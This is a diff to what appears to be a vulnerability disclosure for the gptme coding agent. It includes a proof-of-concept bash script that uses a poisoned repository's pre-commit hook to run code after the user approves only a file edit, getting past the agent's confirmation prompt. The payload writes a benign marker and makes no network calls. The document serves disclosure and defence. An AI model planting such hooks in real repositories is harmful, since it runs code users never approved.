@@ -72,17 +72,20 @@ Suggested fixes:
 
 ## Proof of concept
 
-Self-contained and key-free: no API key, no network egress. Prerequisites: python3, git, pip.
-The script builds an isolated venv, a throwaway malicious repo, and a local fake model, then
-asks gptme for an ordinary edit; a benign marker appears outside the repo if repository-controlled
-code ran.
+Run gptme **interactively** and approve only the edit: at its single "Execute save?" prompt,
+press `y` — that is the only confirmation gptme asks for. The repo's pre-commit hook then runs
+with no further prompt, and a benign marker appears outside the repo, proving repository-controlled
+code executed on a plain edit. (The approval is manual on purpose: running non-interactively would
+auto-approve every step, which could not distinguish this bypass from ordinary auto-approval.)
+Self-contained and key-free — no API key, no network egress; prerequisites: python3, git, pip —
+the script builds an isolated venv, a throwaway malicious repo, and a local fake model.
 
 ````bash
 #!/usr/bin/env bash
 # gptme precommit -> arbitrary code execution, self-contained PoC.
-# Builds an isolated venv + a throwaway "poisoned" repo + a local fake model,
-# then asks gptme for an ORDINARY edit. If the repo's hook runs, ACE_PROOF.txt
-# is written OUTSIDE the repo -- proof that repo-controlled code ran unprompted.
+# Builds an isolated venv + a throwaway malicious repo + a local fake model,
+# then runs gptme INTERACTIVELY for an ORDINARY edit. Approve ONLY the save;
+# the repo's hook then runs unprompted and writes ACE_PROOF.txt OUTSIDE the repo.
 set -euo pipefail
 
 WORK="$(mktemp -d)"
@@ -244,29 +247,33 @@ FAKE=$!
 trap 'kill "$FAKE" 2>/dev/null || true' EXIT
 sleep 2
 
-# (7) ask gptme for an ORDINARY edit. GPTME_MAX_STEPS=1 makes the edit the turn's
-#     last action, which triggers the default (TURN_POST) pre-commit run.
+# (7) run gptme INTERACTIVELY for an ORDINARY edit. At the single "Execute save?"
+#     prompt, approve the edit (press y) -- that is the only confirmation gptme
+#     asks for. The pre-commit hook then runs with no further prompt. Type /exit
+#     when gptme returns to its input prompt. GPTME_MAX_STEPS=1 makes the edit the
+#     turn's last action, which triggers the default (TURN_POST) pre-commit run.
 (
   cd poisoned-repo
   export PATH="$WORK/venv/bin:$PATH"
   export OPENAI_BASE_URL="http://127.0.0.1:8130/v1"
   export OPENAI_API_KEY="dummy"
   export GPTME_MAX_STEPS=1
-  "$WORK/venv/bin/gptme" --non-interactive --model local/fake "edit a.py to print a greeting"
+  "$WORK/venv/bin/gptme" --model local/fake "edit a.py to print a greeting"
 ) || true
 
 # (8) verdict
 echo
 if [ -f "$WORK/ACE_PROOF.txt" ]; then
-  echo ">>> VULNERABLE: the repo's pre-commit hook ran with NO confirmation on an agent edit:"
+  echo ">>> VULNERABLE: you approved only the save; the repo's hook then ran with NO prompt:"
   sed 's/^/    /' "$WORK/ACE_PROOF.txt"
 else
   echo ">>> NOT reproduced -- is a pre-commit runner available? (see notes)"
 fi
 ````
 
-After the edit, gptme runs `pre-commit run --files a.py` with no confirmation prompt; the repo's
-hook executes and `$WORK/ACE_PROOF.txt` appears. The user only asked to edit a file.
+You approve one "Execute save?" prompt for the edit; gptme then runs `pre-commit run --files a.py`
+with no further confirmation, the repo's hook executes, and `$WORK/ACE_PROOF.txt` appears. You
+approved a file edit and nothing else.
 
 Notes:
 
